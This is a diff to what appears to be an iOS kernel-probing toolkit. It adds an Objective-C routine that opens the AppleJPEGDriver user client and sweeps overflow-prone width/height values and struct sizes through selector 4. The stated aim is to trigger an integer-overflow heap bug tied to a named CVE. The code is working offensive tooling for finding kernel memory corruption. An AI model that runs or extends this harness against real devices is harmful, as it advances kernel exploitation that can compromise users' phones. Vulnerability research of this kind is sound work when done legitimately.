@@ -1030,6 +1030,81 @@ NSString *ModFieldProbe(void) {
     return out;
 }
 
+// ---- AppleJPEGDriver sel=4: the startDecoder surface ----------------------
+// The field probe showed the leading 8-byte words do not move any status code,
+// so the drivers are not reading a plain 64-bit field there.  But AppleJPEGDriver
+// sel=4 is the one selector that accepts a 4096-byte struct and answers
+// kIOReturnError, and the module note names "startDecoder/timeout" as the
+// vulnerable path (CVE-2026-20687).  A JPEG decoder's parameters are WIDTH and
+// HEIGHT as 32-bit values, and the classic kernel bug is an unchecked
+// width*height (or width*height*bytes_per_pixel) that overflows and drives a
+// heap copy.  So this puts candidate width/height pairs in the first two 32-bit
+// slots and sweeps them, watching for a fault or a code that changes - a JPEG
+// driver that stops answering "bad argument" the moment width*height is huge
+// is the bug.
+NSString *ModJPEGGeom(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleJPEGDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleJPEGDriver: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"AppleJPEGDriver type=0: OPEN, sel=4 geometry hunt\n"];
+    const size_t N = 4096;
+
+    // candidate 32-bit geometry values, chosen so that pairs overflow:
+    // 0xffff * 0xffff = 0xfffe0001, * 0x10000 = 0xfffe00010000 ...
+    const uint32_t v[] = {0, 1, 2, 16, 64, 256, 1024, 4096, 8192, 16384,
+                          32768, 65535, 65536, 0x10000, 0x100000, 0x1000000,
+                          0x40000000, 0x7fffffff, 0x80000000, 0xffffffff};
+    const int nv = 20;
+
+    // width x height pairs (word0 low 32 = width, word0 high 32 = height)
+    for (int a = 0; a < nv; a++) {
+        for (int b = 0; b < nv; b++) {
+            uint8_t *buf = (uint8_t *)calloc(1, N);
+            if (!buf) break;
+            *(uint32_t *)buf        = v[a];   // width
+            *(uint32_t *)(buf + 4)  = v[b];   // height
+            for (size_t i = 8; i < N; i += 8)
+                *(uint64_t *)(buf + i) = 0xC0DE000000000000ULL + (i / 8) + 1;
+            size_t outn = 4096;
+            uint8_t *ob = (uint8_t *)calloc(1, outn);
+            AveLog([NSString stringWithFormat:@"    JPEG sel=4 %u x %u",
+                   v[a], v[b]);
+            kern_return_t kr = IOConnectCallStructMethod(c, 4, buf, N, ob, &outn);
+            AveLog([NSString stringWithFormat:@"    JPEG sel=4 %u x %u -> kr=%#x",
+                   v[a], v[b], kr]);
+            int nz = 0;
+            for (size_t i = 0; i < outn; i++) if (ob[i]) nz++;
+            if (kr != 0xe00002bc)     // anything other than the baseline error
+                [out appendFormat:@"%u x %u -> kr=%#x out=%zu B nz=%d\n",
+                    v[a], v[b], kr, outn, nz];
+            free(buf); free(ob);
+        }
+    }
+    [out appendString:@"geometry sweep done\n"];
+
+    // and the input size itself, since that is the other unchecked axis
+    const size_t sizes[] = {8, 16, 32, 64, 128, 256, 512, 1024, 2048, 4096,
+                            8192, 16384, 32768, 65536};
+    for (int si = 0; si < 14; si++) {
+        size_t n = sizes[si];
+        uint8_t *buf = (uint8_t *)calloc(1, n);
+        if (!buf) break;
+        *(uint32_t *)buf = 64; *(uint32_t *)(buf + 4) = 64;
+        for (size_t i = 8; i < n; i += 8)
+            *(uint64_t *)(buf + i) = 0xC0DE000000000000ULL + (i / 8) + 1;
+        size_t outn = 65536;
+        uint8_t *ob = (uint8_t *)calloc(1, outn);
+        AveLog([NSString stringWithFormat:@"    JPEG sel=4 struct %zu B", n]);
+        kern_return_t kr = IOConnectCallStructMethod(c, 4, buf, n, ob, &outn);
+        AveLog([NSString stringWithFormat:@"    JPEG sel=4 struct %zu B -> kr=%#x", n, kr]);
+        [out appendFormat:@"struct %zu B -> kr=%#x out=%zu B\n", n, kr, outn];
+        free(buf); free(ob);
+    }
+    IOServiceClose(c);
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1073,6 +1148,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"write hunt"])           return ModWriteHunt();
     if ([name hasPrefix:@"size threshold"])        return ModSizeThreshold();
     if ([name hasPrefix:@"field probe"])          return ModFieldProbe();
+    if ([name hasPrefix:@"jpeg geometry"])        return ModJPEGGeom();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
